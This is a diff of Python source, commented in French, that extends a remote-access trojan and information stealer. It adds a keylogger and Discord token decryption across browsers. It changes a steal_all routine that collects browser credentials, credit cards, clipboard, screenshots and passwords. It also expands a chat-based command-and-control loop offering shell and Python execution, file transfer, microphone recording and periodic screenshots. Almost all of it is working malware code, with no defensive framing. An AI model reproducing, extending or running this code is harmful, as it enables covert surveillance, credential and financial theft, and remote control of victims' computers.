+            payload = base64.b64decode(raw.split(":", 1)[-1] + "==")
+            result  = _discord_aes_decrypt(payload, key)
+            if result and len(result) > 20:
+                send_tagged("DECRYPT", f"[{browser}] `{result}`")
+                return
+        except Exception:
+            continue
+    send_tagged("DECRYPT", "échec sur tous les browsers")
+
+# ══════════════════════════════════════════════════════════════════════════════
+# KEYLOGGER
+# ══════════════════════════════════════════════════════════════════════════════
+
+_keylog_buf    = []
+_keylog_active = False
+_keylog_thread = None
+_keylog_lock   = threading.Lock()
+_KEYLOG_FLUSH_N = 500
+_KEYLOG_FLUSH_S = 60
 
 def keystart():
     global _keylog_active, _keylog_thread, _keylog_buf
     if _keylog_active:
-        send_tagged("KEYLOGGER", "déjà actif")
-        return
-    keyboard       = _import("keyboard")
-    _keylog_active = True
-    _keylog_buf    = []
+        send_tagged("KEYLOGGER", "déjà actif"); return
+    keyboard = _import("keyboard"); _keylog_active = True; _keylog_buf = []
 
     def _on_key(ev):
-        if not _keylog_active:
-            return
+        if not _keylog_active: return
         with _keylog_lock:
             _keylog_buf.append(ev.name)
-            if len(_keylog_buf) >= _KEYLOG_FLUSH_N:
-                _flush_keylog()
+            if len(_keylog_buf) >= _KEYLOG_FLUSH_N: _flush_keylog()
 
     keyboard.on_press(_on_key)
 
@@ -1848,18 +1778,15 @@ def keystart():
         while _keylog_active:
             time.sleep(_KEYLOG_FLUSH_S)
             with _keylog_lock:
-                if _keylog_buf:
-                    _flush_keylog()
+                if _keylog_buf: _flush_keylog()
 
     _keylog_thread = threading.Thread(target=_auto_flush, daemon=True)
     _keylog_thread.start()
     send_tagged("KEYLOGGER", "démarré ✅")
 
 def _flush_keylog():
-    """Doit être appelé sous _keylog_lock."""
     global _keylog_buf
-    if not _keylog_buf:
-        return
+    if not _keylog_buf: return
     text = " ".join(_keylog_buf)
     out  = Path(os.getenv("TEMP","")) / f"{hashlib.md5(b'kl').hexdigest()[:8]}.txt"
     out.write_text(text, encoding="utf-8")
@@ -1870,40 +1797,38 @@ def _flush_keylog():
 def keydump():
     global _keylog_active
     _keylog_active = False
-    try:
-        _import("keyboard").unhook_all()
-    except Exception:
-        pass
+    try: _import("keyboard").unhook_all()
+    except Exception: pass
     with _keylog_lock:
-        if not _keylog_buf:
-            send_tagged("KEYLOG", "vide")
-            return
+        if not _keylog_buf: send_tagged("KEYLOG", "vide"); return
         _flush_keylog()
 
-# ── helper send ───────────────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# HELPER SEND
+# ══════════════════════════════════════════════════════════════════════════════
 
 def _send_text_tagged(results: list, tag: str, empty_msg: str = None, footer: str = ""):
     if not results:
         body = empty_msg if empty_msg else f"{tag}: vide"
         if footer: body += f"\n*Diag:*\n{footer}"
-        send_tagged(tag, body)
-        return
+        send_tagged(tag, body); return
     sep  = "\n\n" if tag in ("BROWSER CREDS", "CREDIT CARDS") else "\n"
     text = sep.join(results)
     temp_path = Path(os.getenv("TEMP", "."))
-    out  = temp_path / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
+    out = temp_path / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
     try:
         out.write_text(text, encoding="utf-8")
     except OSError:
-        # TEMP plein : fallback /tmp ou CWD
         out = Path(".") / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
         out.write_text(text, encoding="utf-8")
-    cap  = f"📄 *{tag}* — {len(results)} entrées"
+    cap = f"📄 *{tag}* — {len(results)} entrées"
     if footer: cap += f"\nDiag: {footer[:200]}"
     send_file(out, caption=cap)
     out.unlink(missing_ok=True)
 
-# ── steal_all — ThreadPoolExecutor(8) ────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# STEAL_ALL — ThreadPoolExecutor(10)
+# ══════════════════════════════════════════════════════════════════════════════
 
 def steal_all():
     sysinfo()
@@ -1914,24 +1839,28 @@ def steal_all():
         steal_clipboard, screenshot, steal_firefox,
         cmd_passwords, cmd_processes, cmd_netstat, cmd_registry, cmd_installed,
     ]
-    with ThreadPoolExecutor(max_workers=8) as ex:
+    with ThreadPoolExecutor(max_workers=10) as ex:
         futs = {ex.submit(fn): fn.__name__ for fn in tasks}
-        for fut in as_completed(futs, timeout=120):
+        for fut in as_completed(futs, timeout=180):
             try:
                 fut.result()
             except Exception as e:
                 send_tagged("TASK ERR", f"`{futs[fut]}`: `{e}`")
 
-# ── deps check ────────────────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# DEPS CHECK
+# ══════════════════════════════════════════════════════════════════════════════
 
 def _check_deps() -> str:
     missing = []
-    for mod in ["win32crypt","win32cred","Crypto.Cipher.AES","mss","keyboard","psutil","PIL","pyaudio"]:
+    for mod in ["win32crypt","win32cred","Crypto.Cipher.AES","mss","keyboard","psutil","PIL","pyaudio","cv2"]:
         try: _import(mod)
         except Exception: missing.append(mod)
     return "OK" if not missing else "MISSING: " + ", ".join(missing)
 
-# ── C2 loop ───────────────────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# C2 LOOP
+# ══════════════════════════════════════════════════════════════════════════════
 
 _last_update   = 0
 _POLL_INTERVAL = 2
@@ -1983,12 +1912,10 @@ _DISPATCH = {
 }
 
 def _handle(text: str, from_chat: int):
-    if str(from_chat) != _chat_id():
-        return
+    if str(from_chat) != _chat_id(): return
     text = text.strip()
     if text in _DISPATCH:
-        threading.Thread(target=_DISPATCH[text], daemon=True).start()
-        return
+        threading.Thread(target=_DISPATCH[text], daemon=True).start(); return
     if text.startswith("/sh "):
         threading.Thread(target=lambda: shell(text[4:]), daemon=True).start()
     elif text.startswith("/py "):
@@ -2015,24 +1942,33 @@ def _handle(text: str, from_chat: int):
         parts = text.split()
         secs  = int(parts[1]) if len(parts) > 1 and parts[1].isdigit() else 10
         threading.Thread(target=lambda: cmd_microphone(secs), daemon=True).start()
+    elif text.startswith("/scrloop"):
+        parts = text.split()
+        interval = int(parts[1]) if len(parts) > 1 and parts[1].isdigit() else 30
+        count    = int(parts[2]) if len(parts) > 2 and parts[2].isdigit() else 10
+        threading.Thread(target=lambda: cmd_screenshot_loop(interval, count), daemon=True).start()
+    elif text.startswith("/decrypt "):
+        cmd_token_decrypt(text[9:].strip())
     elif text == "/help":
         cmds = " ".join(sorted(list(_DISPATCH.keys()) + [
             "/sh","/py","/dl","/ul","/kill","/msgbox",
-            "/wallpaper","/cd","/ls","/zip","/mic",
+            "/wallpaper","/cd","/ls","/zip","/mic","/scrloop","/decrypt",
         ]))
         send_tagged("HELP",
             f"{cmds}\n\n"
             "/sh `<cmd>` — shell\n"
             "/py `<code>` — exec Python\n"
             "/dl `<path>` — download fichier\n"
-            "/ul `<url> <dest>` — upload\n"
+            "/ul `<url> <dest>` — upload fichier\n"
             "/kill `<pid>` — kill process\n"
             "/msgbox `<texte>` — popup écran\n"
             "/wallpaper `<url|path>` — fond d'écran\n"
             "/cd `<path>` — changer dossier\n"
             "/ls `<path>` — lister dossier\n"
             "/zip `<path>` — zipper et envoyer\n"
-            "/mic `<secondes>` — enregistrer micro"
+            "/mic `<secondes>` — enregistrer micro\n"
+            "/scrloop `<interval> <count>` — screenshots périodiques\n"
+            "/decrypt `<token_brut>` — déchiffrer token Discord"
         )
 
 def shell(cmd: str):
@@ -2095,7 +2031,9 @@ def c2_loop():
             backoff = min(backoff * 2, _MAX_BACKOFF)
         time.sleep(backoff + random.uniform(0, 1))
 
-# ── entry point ───────────────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# ENTRY POINT
+# ══════════════════════════════════════════════════════════════════════════════
 
 def run():
     _install_deps()
